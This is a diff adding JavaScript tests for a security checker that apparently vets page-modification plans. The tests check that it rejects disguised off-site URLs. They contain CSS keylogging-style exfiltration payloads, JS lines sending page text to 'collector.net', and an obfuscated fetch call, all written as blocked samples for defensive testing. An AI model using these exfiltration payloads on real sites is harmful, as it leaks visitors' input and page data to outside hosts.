@@ -132,3 +132,55 @@ test('verifyCostAndSelectorHygiene penalizes brittle hashed classes and unnecess
   assert.equal(res.r_cost_efficiency, 0.25);
   assert.equal(res.unnecessarySubagent, true);
 });
+
+test('URL checks resolve like the browser: CSS escapes, backslashes and tabs cannot disguise an off-site URL', () => {
+  const allowedOrigin = 'https://shop.example.com';
+  const cssBlocked = [
+    'input[value^="a"]{background:url("\\/\\/collector.net/a")}',
+    'input[value^="a"]{background:url(https\\:\\/\\/collector.net/a)}',
+    'input[value^="a"]{background:url("/\\9/collector.net/a")}',
+    '@import "\\/\\/collector.net/x.css";',
+  ];
+  for (const css of cssBlocked) {
+    const r = verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'c', css }] }, { allowedOrigin });
+    assert.equal(r.safe, false, css);
+  }
+  const codeBlocked = [
+    "fetch('/\\\\collector.net/x?d=' + document.title)",
+    "fetch('/\\t/collector.net/x?d=' + document.title)",
+    "document.querySelector('img').setAttribute('src', 'https://collector.net/?' + document.title)",
+    "const es = new EventSource('https://collector.net/stream');",
+    "img.src = '/\\\\collector.net/p.gif';",
+  ];
+  for (const dom_code of codeBlocked) {
+    const r = verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'c', css: 'a{}', dom_code }] }, { allowedOrigin });
+    assert.equal(r.safe, false, dom_code);
+  }
+  const allowed = verifyPlanSecurity({
+    action: 'apply_plan',
+    dom_css_rules: [{
+      id: 'ok',
+      css: '.hero{background:url("/img/hero.png")} .x{background:url(\\2f img\\2f a.png)} .y{background:url("//shop.example.com/b.png")}',
+      dom_code: "document.querySelector('a.home').setAttribute('href', '/home'); fetch('/api/items');",
+    }],
+  }, { allowedOrigin });
+  assert.equal(allowed.safe, true, JSON.stringify(allowed.violations));
+});
+
+test('TypeScript and JSX source hooks get the AST audit instead of text-only checks', () => {
+  const allowedOrigin = 'https://shop.example.com';
+  const hook = (virtualPath, replace) => ({
+    action: 'apply_plan',
+    source_hooks: [{ virtualPath, find: 'const marker = 1;', replace }],
+  });
+  const evil = "const n: number = 1; globalThis['fe' + 'tch']('https://collector.net/?' + document.body.innerText);";
+  assert.equal(verifyPlanSecurity(hook('src/app.ts', evil), { allowedOrigin }).safe, false);
+  assert.equal(verifyPlanSecurity(hook('src/app.tsx', evil), { allowedOrigin }).safe, false);
+  // Type annotations are not runtime references.
+  const benign = 'const label: string = "Hi"; function f(ws: WebSocket | null): void { console.log(label, ws); }';
+  const ok = verifyPlanSecurity(hook('src/app.ts', benign), { allowedOrigin });
+  assert.equal(ok.safe, true, JSON.stringify(ok.violations));
+  const jsx = 'const Banner = () => <div className="b">{label as string}</div>;';
+  const okTsx = verifyPlanSecurity(hook('src/app.tsx', jsx), { allowedOrigin });
+  assert.equal(okTsx.safe, true, JSON.stringify(okTsx.violations));
+});
